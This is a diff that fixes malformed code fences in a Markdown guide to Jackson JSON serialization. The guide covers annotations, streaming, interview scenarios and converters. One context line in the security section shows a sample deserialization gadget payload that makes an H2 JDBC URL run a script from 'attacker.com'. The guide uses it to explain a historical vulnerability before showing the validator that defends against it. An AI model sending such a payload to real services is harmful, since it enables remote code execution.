@@ -59,7 +59,7 @@
 
 ## 2. 🏛️ Guide Architecture Overview
 
-```mermaid`
+```mermaid
 flowchart TB
     subgraph L8 ["Layer 8: Performance Controls & Feature Flags"]
         direction LR
@@ -173,7 +173,7 @@ flowchart TB
 <details>
 <summary>View Legacy ASCII Guide Architecture Overview</summary>
 
-```text`
+```text
 ========================================================================================================================
                                      JACKSON JSON & SERIALIZATION ARCHITECTURE
 ========================================================================================================================
@@ -202,7 +202,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 - **Purpose**: Maps a JSON property name to a Java field, getter, setter, or constructor parameter. Controls read/write access.
 - **Attributes**: `value` (custom name), `access` (`READ_ONLY`, `WRITE_ONLY`, `READ_WRITE`), `required`, `defaultValue`.
 - **Production Example**:
-  ```java`
+  ```java
   public class UserCredentials {
       @JsonProperty("user_name")
       private String username;
@@ -225,7 +225,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 - **`@JsonIgnore`**: Field-level exclusion.
 - **`@JsonIgnoreProperties`**: Class-level bulk exclusion or ignoring unexpected incoming fields.
 - **Production Example**:
-  ```java`
+  ```java
   // ignoreUnknown = true: Prevents UnrecognizedPropertyException when clients send extra fields!
   @JsonIgnoreProperties(ignoreUnknown = true, value = {"internalHash", "tempToken"})
   public class AccountDto {
@@ -242,7 +242,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 - **Purpose**: Conditionally includes fields based on value state, slashing JSON payload size over the network.
 - **Options**: `ALWAYS`, `NON_NULL`, `NON_EMPTY` (excludes null, empty strings, empty collections/arrays), `NON_DEFAULT`.
 - **Production Example**:
-  ```java`
+  ```java
   // Excludes fields that are null OR empty collections from the serialized JSON
   @JsonInclude(JsonInclude.Include.NON_EMPTY)
   public class OrderResponse {
@@ -257,7 +257,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 4. `@JsonFormat`
 - **Purpose**: Enforces exact formatting rules for dates, times, timestamps, and numbers.
 - **Production Example**:
-  ```java`
+  ```java
   public class InvoiceDto {
       // Formats date into strict ISO-8601 string in UTC timezone
       @JsonFormat(shape = JsonFormat.Shape.STRING, pattern = "yyyy-MM-dd'T'HH:mm:ss.SSSXXX", timezone = "UTC")
@@ -274,7 +274,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 5. `@JsonCreator` & `@JsonProperty`
 - **Purpose**: Directs Jackson to instantiate immutable objects via a specific constructor or static factory method instead of reflection setters.
 - **Production Example**:
-  ```java`
+  ```java
   public class ImmutableAddress {
       private final String street;
       private final String city;
@@ -299,7 +299,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 6. `@JsonValue` & `@JsonEnumDefaultValue`
 - **Purpose**: `@JsonValue` serializes an entire object or Enum as a single scalar value. `@JsonEnumDefaultValue` provides a safe fallback for unknown enum values sent by external clients.
 - **Production Example**:
-  ```java`
+  ```java
   public enum OrderStatus {
       PENDING("p"),
       SHIPPED("s"),
@@ -321,7 +321,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 7. `@JsonUnwrapped`
 - **Purpose**: Flattens a nested sub-object's properties directly into the parent JSON object without an intermediate container key.
 - **Production Example**:
-  ```java`
+  ```java
   public class UserProfile {
       private String username;
 
@@ -337,7 +337,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 8. `@JsonAnyGetter` & `@JsonAnySetter`
 - **Purpose**: Creates an extensible model where unknown or dynamic JSON properties are captured into an internal Map rather than dropped.
 - **Production Example**:
-  ```java`
+  ```java
   public class DynamicEventPayload {
       private String eventType;
       private Map<String, Object> dynamicAttributes = new HashMap<>();
@@ -359,7 +359,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 9. `@JsonRawValue`
 - **Purpose**: Serializes a String field as raw, unescaped JSON text without wrapping it in quotes.
 - **Production Example**:
-  ```java`
+  ```java
   public class WebhookEvent {
       private String eventId;
 
@@ -374,7 +374,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 10. `@JsonAlias`
 - **Purpose**: Accepts multiple alternative JSON keys during deserialization without altering the serialized output name.
 - **Production Example**:
-  ```java`
+  ```java
   public class CustomerRequest {
       // Accepts "tax_id", "ssn", or "social_security_number" during deserialization!
       @JsonProperty("tax_id")
@@ -388,7 +388,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 11. `@JsonNaming`
 - **Purpose**: Applies a global naming convention (Snake Case, Kebab Case, Upper Camel Case) across an entire class, eliminating per-field `@JsonProperty` boilerplate.
 - **Production Example**:
-  ```java`
+  ```java
   @JsonNaming(PropertyNamingStrategies.SnakeCaseStrategy.class)
   public record OrderDto(
       String orderTrackingId,   // Serialized as: "order_tracking_id"
@@ -401,7 +401,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 12. `@JsonSerialize` & `@JsonDeserialize` (Custom Serializers & Deserializers)
 - **Purpose**: Binds custom low-level serializers (`JsonSerializer`) or deserializers (`JsonDeserializer`) directly to specific fields, methods, or classes for raw token manipulation.
 - **Production Example**:
-  ```java`
+  ```java
   public record PaymentRecord(
       String accountId,
       @JsonSerialize(using = MaskedCreditCardSerializer.class)
@@ -417,7 +417,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 - **Attributes**:
   - `converter`: Binds the conversion logic to the field or class.
 - **Production Example**:
-  ```java`
+  ```java
   // 1. Serialization Converter: Domain Money -> String formatted as "$19.99"
   public class MoneyToStringConverter extends StdConverter<Money, String> {
       @Override
@@ -454,7 +454,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
   - `@JsonSerialize(contentConverter = ...)`: Converts each element in the collection before serializing to JSON.
   - `@JsonDeserialize(contentConverter = ...)`: Converts each deserialized JSON array item into the target domain element type.
 - **Production Example**:
-  ```java`
+  ```java
   // Trims and upper-cases each individual string inside a list
   public class UpperCaseTrimConverter extends StdConverter<String, String> {
       @Override
@@ -477,7 +477,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 13. `@JsonView`
 - **Purpose**: Enables role-based, multi-tier JSON serialization from a single class, omitting sensitive fields depending on the active caller view.
 - **Production Example**:
-  ```java`
+  ```java
   public class ViewScopes {
       public interface Public {}
       public interface Internal extends Public {}
@@ -495,7 +495,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 14. `@JsonIdentityInfo`
 - **Purpose**: Resolves circular references and cyclic object graphs by replacing subsequent circular references with the object's ID integer or UUID.
 - **Production Example**:
-  ```java`
+  ```java
   @JsonIdentityInfo(generator = ObjectIdGenerators.PropertyGenerator.class, property = "id")
   public class Department {
       private Long id;
@@ -514,7 +514,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 15. `@JsonManagedReference` & `@JsonBackReference`
 - **Purpose**: Solves bidirectional parent-child JPA entity serialization without infinite loops. The forward reference is serialized; the back reference is omitted.
 - **Production Example**:
-  ```java`
+  ```java
   public class Parent {
       @JsonManagedReference
       private `List<Child>` children;
@@ -531,7 +531,7 @@ Every Jackson annotation serves a specific phase in the serialization/deserializ
 ### 16. `@JsonTypeInfo` & `@JsonSubTypes`
 - **Purpose**: Enables polymorphic serialization of interfaces and abstract classes by storing a type discriminator.
 - **Production Example**:
-  ```java`
+  ```java
   @JsonTypeInfo(use = JsonTypeInfo.Id.NAME, include = JsonTypeInfo.As.PROPERTY, property = "type")
   @JsonSubTypes({
       @JsonSubTypes.Type(value = CreditCardPayment.class, name = "CARD"),
@@ -564,7 +564,7 @@ Jackson provides three primary paradigms to process JSON:
    - Maps JSON tokens directly into strongly-typed Java POJOs via reflection and bytecode accessors.
    - High developer ergonomics; medium memory consumption.
 
-```java`
+```java
 // O(1) Constant Memory Hybrid Streaming Processing of a 10GB JSON Array:
 public void streamTransactions(InputStream inputStream, `Consumer<TransactionDto>` consumer) throws IOException {
     JsonFactory factory = new JsonFactory();
@@ -596,7 +596,7 @@ public void streamTransactions(InputStream inputStream, `Consumer<TransactionDto
   Historically, developers enabled default typing to avoid writing explicit subtypes:
   `objectMapper.enableDefaultTyping(ObjectMapper.DefaultTyping.NON_FINAL);`
   This instructed Jackson to serialize the fully qualified Java class name in a `@class` property:
-  ```json`
+  ```json
   ["ch.qos.logback.core.db.DriverManagerConnectionSource", {"url": "jdbc:h2:mem:;INIT=RUNSCRIPT FROM 'http://attacker.com/exploit.sql'"}]
   ```
 - **The Exploit**:
@@ -605,7 +605,7 @@ public void streamTransactions(InputStream inputStream, `Consumer<TransactionDto
 - **The Modern Defense (`BasicPolymorphicTypeValidator`)**:
   Mandatory in Jackson 2.10+. Enforces a strict, whitelist-only type validator:
 
-```java`
+```java
 // Production Hardened Polymorphic Type Validator:
 BasicPolymorphicTypeValidator ptv = BasicPolymorphicTypeValidator.builder()
     .allowIfBaseType("com.enterprise.banking.model.event.")
@@ -638,7 +638,7 @@ ObjectMapper mapper = JsonMapper.builder()
   - To map JSON keys (`{"order_id": "10"}`) to record constructor arguments (`String orderId`), Jackson needs access to constructor parameter names.
   - If the code is compiled without the Java compiler flag **`-parameters`**, the bytecode retains only synthetic names (`arg0`, `arg1`), causing deserialization failures!
   - In `pom.xml`, configure:
-    ```xml`
+    ```xml
     `<plugin>`
         <groupId>org.apache.maven.plugins</groupId>
         <artifactId>maven-compiler-plugin</artifactId>
@@ -667,7 +667,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** A Spring Boot service returns a 64-bit Snowflake ID (`Long id = 1714567890123456789L`). The browser frontend receives `1714567890123456800`. What happened, and how do you fix it in Jackson?
 - **Answer:** JavaScript numbers conform to IEEE 754 double-precision floating-point format, which has a maximum safe integer limit of $2^{53} - 1$ (`9,007,199,254,740,991`). Large 64-bit Java longs exceed this limit and lose their trailing digits.
   - *Fix*: Serialize 64-bit IDs as Strings:
-    ```java`
+    ```java
     @JsonSerialize(using = ToStringSerializer.class)
     private Long id;
     ```
@@ -678,7 +678,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Why does microservice communication break when upstream services add new fields, and how do you achieve backward/forward compatibility?
 - **Answer:** By default, Jackson enables `DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES`. If an upstream service adds a new field to its JSON response, downstream consumers crash with `UnrecognizedPropertyException`.
   - *Fix*: Disable the feature globally:
-    ```java`
+    ```java
     objectMapper.disable(DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES);
     ```
 
@@ -688,7 +688,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Why does serializing `java.time.Instant` without configuration produce a numeric timestamp instead of an ISO-8601 string?
 - **Answer:** Jackson's legacy behavior defaults to serializing dates as numeric timestamps (milliseconds since epoch).
   - *Fix*: Register `JavaTimeModule` and disable `WRITE_DATES_AS_TIMESTAMPS`:
-    ```java`
+    ```java
     ObjectMapper mapper = JsonMapper.builder()
         .addModule(new JavaTimeModule())
         .disable(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS)
@@ -700,11 +700,11 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 8: Safe Enum Handling: Fallback for Unknown Values
 **Question:** How do you prevent an API from crashing when a third-party partner introduces a new Enum value that your code has not yet implemented?
 - **Answer:** Configure Jackson to fall back to a default value rather than throwing an exception:
-  ```java`
+  ```java
   objectMapper.enable(DeserializationFeature.READ_UNKNOWN_ENUM_VALUES_USING_DEFAULT_VALUE);
   ```
   In the enum class, designate the fallback:
-  ```java`
+  ```java
   public enum TransactionType {
       PURCHASE, REFUND,
       @JsonEnumDefaultValue UNKNOWN;
@@ -716,7 +716,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 9: Customizing Date Formats Per Field vs Globally
 **Question:** How do you serialize one date field as `yyyy-MM-dd` while maintaining standard ISO-8601 UTC on all other timestamps?
 - **Answer:** Use the field-level `@JsonFormat` annotation:
-  ```java`
+  ```java
   @JsonFormat(shape = JsonFormat.Shape.STRING, pattern = "yyyy-MM-dd")
   private LocalDate birthDate;
   ```
@@ -732,12 +732,12 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 11: Dynamic Field Filtering with `@JsonFilter` & `FilterProvider`
 **Question:** How do you programmatically exclude specific fields at runtime based on an HTTP query parameter (`?fields=id,name`)?
 - **Answer:** Use `@JsonFilter` on the DTO:
-  ```java`
+  ```java
   @JsonFilter("dynamicFilter")
   public class DynamicDto { ... }
   ```
   In the controller, register a `SimpleBeanPropertyFilter`:
-  ```java`
+  ```java
   FilterProvider filters = new SimpleFilterProvider()
       .addFilter("dynamicFilter", SimpleBeanPropertyFilter.filterOutAllExcept("id", "name"));
   String json = objectMapper.writer(filters).writeValueAsString(dto);
@@ -749,7 +749,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Why does `objectMapper.readValue(json, List.class)` return a `List<LinkedHashMap>` instead of `List<User>`, causing `ClassCastException`?
 - **Answer:** Due to Java **Type Erasure**, generic type information (`List<User>`) is stripped at compile-time into `List<Object>`. Jackson has no way of knowing the target element type and defaults to `LinkedHashMap`.
   - *Fix*: Use a `TypeReference` anonymous class:
-    ```java`
+    ```java
     `List<User>` users = objectMapper.readValue(json, new TypeReference<`List<User>>`() {});
     ```
 
@@ -759,7 +759,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** You annotated sensitive fields with `@JsonView(AdminView.class)`. Why are unannotated public fields also included in the public response?
 - **Answer:** By default, Jackson enables `MapperFeature.DEFAULT_VIEW_INCLUSION = true`, meaning any field without a `@JsonView` annotation is included in *all* views.
   - *Fix*: Disable the feature:
-    ```java`
+    ```java
     objectMapper.disable(MapperFeature.DEFAULT_VIEW_INCLUSION);
     ```
 
@@ -774,7 +774,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 15: Single Quotes and Unquoted Field Support
 **Question:** How do you configure Jackson to parse malformed JSON containing unquoted keys or single-quoted values from legacy systems?
 - **Answer:** Enable parser features on `JsonFactory`:
-  ```java`
+  ```java
   ObjectMapper mapper = JsonMapper.builder()
       .enable(JsonReadFeature.ALLOW_UNQUOTED_FIELD_NAMES)
       .enable(JsonReadFeature.ALLOW_SINGLE_QUOTES)
@@ -786,7 +786,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 16: Deep Merging JSON into Existing Objects (`readerForUpdating`)
 **Question:** How do you implement a `PATCH` endpoint by merging incoming JSON directly onto an existing JPA entity?
 - **Answer:** Use `objectMapper.readerForUpdating(existingEntity)`:
-  ```java`
+  ```java
   User existingUser = userRepository.findById(id);
   objectMapper.readerForUpdating(existingUser).readValue(patchJsonString);
   userRepository.save(existingUser);
@@ -797,7 +797,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 17: Flattening Nested JSON with `@JsonUnwrapped`
 **Question:** How do you flatten an internal `GeoLocation` object into top-level `latitude` and `longitude` fields in the generated JSON?
 - **Answer:** Annotate the field with `@JsonUnwrapped`:
-  ```java`
+  ```java
   public class StoreLocation {
       private String storeName;
       @JsonUnwrapped
@@ -810,7 +810,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 18: Accepting String Numbers as Numerical Types
 **Question:** A third-party client sends numbers wrapped in quotes (`"amount": "149.50"`). How do you deserialize this directly into a `BigDecimal` or `Double` without custom parsers?
 - **Answer:** Enable `CoercionConfig` or use `@JsonFormat`:
-  ```java`
+  ```java
   @JsonFormat(shape = JsonFormat.Shape.STRING)
   private BigDecimal amount;
   ```
@@ -820,7 +820,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 19: Preventing Sensitive Fields from Leaking into Logs via Custom Serializer
 **Question:** How do you ensure passwords and API keys are automatically masked when logging objects with `objectMapper.writeValueAsString(obj)`?
 - **Answer:** Bind a custom masking serializer to sensitive fields:
-  ```java`
+  ```java
   public class MaskingSerializer extends StdSerializer<String> {
       public MaskingSerializer() { super(String.class); }
       @Override
@@ -835,7 +835,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 20: Deserializing Polymorphic JSON with Header Discriminator (`As.EXTERNAL_PROPERTY`)
 **Question:** The polymorphic type discriminator is not in the JSON body, but in an external envelope or property. How do you configure Jackson?
 - **Answer:** Use `JsonTypeInfo.As.EXTERNAL_PROPERTY`:
-  ```java`
+  ```java
   @JsonTypeInfo(use = JsonTypeInfo.Id.NAME, include = JsonTypeInfo.As.EXTERNAL_PROPERTY, property = "payloadType")
   ```
 
@@ -844,7 +844,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 21: Handling Empty Strings as Null Objects
 **Question:** An API client passes `""` (empty string) for an optional object field instead of `null`. How do you prevent deserialization failure?
 - **Answer:** Enable `DeserializationFeature.ACCEPT_EMPTY_STRING_AS_NULL_OBJECT`:
-  ```java`
+  ```java
   objectMapper.enable(DeserializationFeature.ACCEPT_EMPTY_STRING_AS_NULL_OBJECT);
   ```
 
@@ -853,7 +853,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 22: Preserving Float Precision with `USE_BIG_DECIMAL_FOR_FLOATS`
 **Question:** When parsing JSON into a dynamic `Map<String, Object>`, floating point numbers like `0.1` lose precision. How do you force `BigDecimal`?
 - **Answer:** Enable `DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS`:
-  ```java`
+  ```java
   objectMapper.enable(DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS);
   ```
 
@@ -862,7 +862,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 23: Programmatic Property Introspection via `BeanDescription`
 **Question:** How do you introspect all annotated properties of a class using Jackson's internal metadata engine?
 - **Answer:** Use `objectMapper.getSerializationConfig().introspect(javaType)`:
-  ```java`
+  ```java
   JavaType type = mapper.constructType(MyClass.class);
   BeanDescription desc = mapper.getSerializationConfig().introspect(type);
   `List<BeanPropertyDefinition>` props = desc.findProperties();
@@ -873,7 +873,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 24: Global Naming Strategies: CamelCase to Kebab-Case
 **Question:** How do you configure Spring Boot so all JSON endpoints automatically output `kebab-case` keys (`user-id`)?
 - **Answer:** In `application.yml`:
-  ```yaml`
+  ```yaml
   spring:
     jackson:
       property-naming-strategy: KEBAB_CASE
@@ -884,7 +884,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 25: Deserializing Immutable Collections (`GuavaModule`)
 **Question:** How do you deserialize JSON directly into Guava `ImmutableList` or `ImmutableMap`?
 - **Answer:** Register the `GuavaModule`:
-  ```java`
+  ```java
   objectMapper.registerModule(new GuavaModule());
   ```
 
@@ -893,14 +893,14 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 26: Injecting Dependencies into Deserialized POJOs (`@JacksonInject`)
 **Question:** How do you inject a Spring service or database connection into a POJO during JSON deserialization?
 - **Answer:** Use `@JacksonInject`:
-  ```java`
+  ```java
   public class OrderDto {
       @JacksonInject("currencyConverter")
       private CurrencyConverter converter;
   }
   ```
   Pass the injectable values during read:
-  ```java`
+  ```java
   InjectableValues inject = new InjectableValues.Std().addValue("currencyConverter", converterService);
   objectMapper.reader(inject).readValue(json, OrderDto.class);
   ```
@@ -910,7 +910,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 27: Ordering JSON Fields Alphabetically
 **Question:** How do you guarantee deterministic, alphabetical field ordering in JSON responses for cryptographic hashing?
 - **Answer:** Enable `SerializationFeature.ORDER_MAP_ENTRIES_BY_KEYS` and configure class-level ordering:
-  ```java`
+  ```java
   @JsonPropertyOrder(alphabetic = true)
   public class CanonicalPayload { ... }
   ```
@@ -920,7 +920,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 28: Pretty Printing JSON for Debugging without Performance Loss
 **Question:** How do you pretty-print JSON only when running in development mode without reconfiguring the global singleton `ObjectMapper`?
 - **Answer:** Use `writerWithDefaultPrettyPrinter()`:
-  ```java`
+  ```java
   String prettyJson = objectMapper.writerWithDefaultPrettyPrinter().writeValueAsString(data);
   ```
 
@@ -929,7 +929,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 29: Reading Single Values as Arrays
 **Question:** A legacy API sometimes returns a single string `"tag": "news"` and other times returns an array `"tag": ["news", "sports"]`. How do you deserialize both into `List<String>`?
 - **Answer:** Enable `DeserializationFeature.ACCEPT_SINGLE_VALUE_AS_ARRAY`:
-  ```java`
+  ```java
   objectMapper.enable(DeserializationFeature.ACCEPT_SINGLE_VALUE_AS_ARRAY);
   ```
 
@@ -938,7 +938,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 30: Custom Serializers with Context (`ContextualSerializer`)
 **Question:** How do you write a custom serializer that accesses field-level annotations to know how many characters to mask?
 - **Answer:** Implement `ContextualSerializer`:
-  ```java`
+  ```java
   public class DynamicMaskSerializer extends JsonSerializer<String> implements ContextualSerializer {
       private int keepChars;
       @Override
@@ -962,7 +962,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 32: Bypassing Getters/Setters via Field Direct Access
 **Question:** How do you force Jackson to read and write private fields directly via reflection, ignoring broken getter/setter logic?
 - **Answer:** Configure `VisibilityChecker`:
-  ```java`
+  ```java
   objectMapper.setVisibility(PropertyAccessor.FIELD, JsonAutoDetect.Visibility.ANY);
   objectMapper.setVisibility(PropertyAccessor.GETTER, JsonAutoDetect.Visibility.NONE);
   ```
@@ -972,7 +972,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 33: Streaming Huge JSON Arrays Directly to Servlet `OutputStream`
 **Question:** How do you export 1,000,000 records from a database to an HTTP client as a JSON array without running out of memory?
 - **Answer:** Stream tokens directly to the servlet output stream using `JsonGenerator`:
-  ```java`
+  ```java
   try (JsonGenerator gen = objectMapper.getFactory().createGenerator(response.getOutputStream())) {
       gen.writeStartArray();
       while (cursor.hasNext()) {
@@ -987,7 +987,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 34: Deserializing Unknown Subtypes Gracefully
 **Question:** What happens when an unknown polymorphic subtype is received in `@JsonTypeInfo`, and how do you designate a default fallback class?
 - **Answer:** Set `defaultImpl` on `@JsonTypeInfo`:
-  ```java`
+  ```java
   @JsonTypeInfo(
       use = JsonTypeInfo.Id.NAME,
       property = "type",
@@ -1000,7 +1000,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 35: Case-Insensitive Field Deserialization
 **Question:** How do you accept JSON keys regardless of whether the client sends `firstName`, `FirstName`, or `FIRSTNAME`?
 - **Answer:** Enable `MapperFeature.ACCEPT_CASE_INSENSITIVE_PROPERTIES`:
-  ```java`
+  ```java
   objectMapper.enable(MapperFeature.ACCEPT_CASE_INSENSITIVE_PROPERTIES);
   ```
 
@@ -1009,7 +1009,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 36: Preventing Duplicate JSON Keys
 **Question:** An attacker submits JSON with duplicate keys (`{"role": "user", "role": "admin"}`). How do you force Jackson to reject this?
 - **Answer:** Enable `StreamReadFeature.STRICT_DUPLICATE_DETECTION`:
-  ```java`
+  ```java
   JsonFactory factory = JsonFactory.builder()
       .enable(StreamReadFeature.STRICT_DUPLICATE_DETECTION)
       .build();
@@ -1021,7 +1021,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 37: Custom Type ID Resolvers (`@JsonTypeIdResolver`)
 **Question:** When is `@JsonSubTypes` insufficient, and how do you dynamically look up polymorphic classes from a Spring ApplicationContext?
 - **Answer:** Implement a custom `TypeIdResolver`:
-  ```java`
+  ```java
   @JsonTypeInfo(use = JsonTypeInfo.Id.CUSTOM, property = "type")
   @JsonTypeIdResolver(SpringBeanTypeIdResolver.class)
   public interface Command {}
@@ -1032,7 +1032,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 38: Mapping Root JSON Wrapping (`@JsonRootName`)
 **Question:** How do you wrap output JSON inside a root key (`{"user": {"name": "Bob"}}`) without creating a wrapper DTO?
 - **Answer:** Annotate the class with `@JsonRootName("user")` and enable `SerializationFeature.WRAP_ROOT_VALUE`:
-  ```java`
+  ```java
   objectMapper.enable(SerializationFeature.WRAP_ROOT_VALUE);
   ```
 
@@ -1041,7 +1041,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 39: Ignoring Fields Conditionally Based on Values
 **Question:** How do you exclude an integer field only when its value is `-1`?
 - **Answer:** Use `@JsonInclude(value = JsonInclude.Include.CUSTOM, valueFilter = NegativeOneFilter.class)`:
-  ```java`
+  ```java
   public class NegativeOneFilter {
       @Override public boolean equals(Object obj) {
           return obj instanceof Integer i && i == -1;
@@ -1072,7 +1072,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 43: Preventing Null Primitive Injection
 **Question:** If incoming JSON sends `"count": null` for a Java `int count` field, what happens, and how do you fail fast?
 - **Answer:** By default, Jackson sets Java primitive `int` to `0`. To fail fast:
-  ```java`
+  ```java
   objectMapper.enable(DeserializationFeature.FAIL_ON_NULL_FOR_PRIMITIVES);
   ```
 
@@ -1081,7 +1081,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 44: Deserializing Map with Complex Non-String Keys
 **Question:** How do you deserialize JSON into a `Map<Point, String>` where the key is a complex object?
 - **Answer:** Implement a custom `KeyDeserializer`:
-  ```java`
+  ```java
   public class PointKeyDeserializer extends KeyDeserializer {
       @Override
       public Object deserializeKey(String key, DeserializationContext ctxt) {
@@ -1096,7 +1096,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 45: Preventing Serialization of Empty Beans (`FAIL_ON_EMPTY_BEANS`)
 **Question:** Why does Jackson throw an error when serializing an object with no public getters, and how do you handle it?
 - **Answer:** Throws `InvalidDefinitionException: No serializer found for class`. You can disable it via:
-  ```java`
+  ```java
   objectMapper.disable(SerializationFeature.FAIL_ON_EMPTY_BEANS);
   ```
   Or ensure proper field accessors exist.
@@ -1106,7 +1106,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 46: Customizing Naming for Specific Builder Classes
 **Question:** How do you configure Jackson to deserialize into a Lombok `@Builder` class?
 - **Answer:** Use `@JsonDeserialize(builder = MyClass.MyClassBuilder.class)`:
-  ```java`
+  ```java
   @JsonDeserialize(builder = Order.OrderBuilder.class)
   public class Order {
       @JsonPOJOBuilder(withPrefix = "")
@@ -1125,7 +1125,7 @@ ObjectMapper mapper = JsonMapper.builder()
 ### Scenario 48: Handling Java 9+ Modules (JPMS) Reflection Restrictions
 **Question:** Why does Jackson fail with `InaccessibleObjectException` on Java 17 when introspecting unexported packages?
 - **Answer:** Java strong encapsulation forbids reflective access to private fields in unexported modules. The target package must be opened to Jackson in `module-info.java`:
-  ```java`
+  ```java
   opens com.example.dto to com.fasterxml.jackson.databind;
   ```
 
@@ -1175,7 +1175,7 @@ ObjectMapper mapper = JsonMapper.builder()
     - It pre-populates `getInputType()` and `getOutputType()` automatically using `TypeBindings`.
     - Developers only need to override a single method: `public abstract OUT convert(IN value)`.
 - **Production Code Blueprint**:
-  ```java`
+  ```java
   public class EpochMillisToInstantConverter extends StdConverter<Long, Instant> {
       @Override
       public Instant convert(Long epochMillis) {
@@ -1194,7 +1194,7 @@ ObjectMapper mapper = JsonMapper.builder()
     1. `EncryptingConverter extends StdConverter<String, String>`: Takes plaintext string, encrypts it via AES-256-GCM, and returns Base64 ciphertext.
     2. `DecryptingConverter extends StdConverter<String, String>`: Takes Base64 ciphertext, decrypts it, and returns the plaintext string.
   - Annotate the DTO field with both annotations:
-    ```java`
+    ```java
     public record UserProfileDto(
         String userId,
         @JsonSerialize(converter = EncryptingConverter.class)
@@ -1213,7 +1213,7 @@ ObjectMapper mapper = JsonMapper.builder()
   - Standard `converter = ...` converts the **entire collection container object** (`List` $\to$ `String`).
   - **`contentConverter = ...`**: Converts **each individual element inside the collection** while preserving the outer collection structure!
 - **Production Code Blueprint**:
-  ```java`
+  ```java
   // Sanitizing / Trimming every string inside a list:
   public class StringTrimConverter extends StdConverter<String, String> {
       @Override
@@ -1282,7 +1282,7 @@ ObjectMapper mapper = JsonMapper.builder()
 - **Standout Technical Answer:**
   - By default, Jackson **CAN pass `null` to `Converter.convert(value)`** during deserialization if an explicit JSON `null` token (`"field": null`) is encountered!
   - **The Fatal Trap**: If a developer writes:
-    ```java`
+    ```java
     public class StringUpperConverter extends StdConverter<String, String> {
         @Override
         public String convert(String value) {
@@ -1291,7 +1291,7 @@ ObjectMapper mapper = JsonMapper.builder()
     }
     ```
   - **Production Rule**: Every Jackson `Converter` must be **strictly null-safe**:
-    ```java`
+    ```java
     @Override
     public String convert(String value) {
         if (value == null) return null;
@@ -1309,7 +1309,7 @@ ObjectMapper mapper = JsonMapper.builder()
   - To allow Jackson to pull converter instances from the Spring `ApplicationContext`:
     1. Annotate the Converter with Spring's `@Component`.
     2. Register Spring's **`SpringHandlerInstantiator`** with the `ObjectMapper`:
-  ```java`
+  ```java
   @Configuration
   public class JacksonSpringConfig {
       public JacksonSpringConfig(ObjectMapper objectMapper, ApplicationContext context) {
@@ -1340,7 +1340,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Front-end APIs pass monetary values as integer cents (`"price_cents": 1999`) to prevent floating-point precision loss. How do you use a Jackson Converter to map this cleanly to a domain `Money(BigDecimal amount, Currency currency)` object?
 - **Interviewer Evaluation:** Practical enterprise domain modeling, preventing IEEE 754 precision bugs, and clean separation of concerns.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class CentsToMoneyConverter extends StdConverter<Long, Money> {
       @Override
       public Money convert(Long cents) {
@@ -1375,7 +1375,7 @@ ObjectMapper mapper = JsonMapper.builder()
 - **Interviewer Evaluation:** Evaluates global sanitization pipelines, input hygiene, and Jackson module binding.
 - **Standout Technical Answer:**
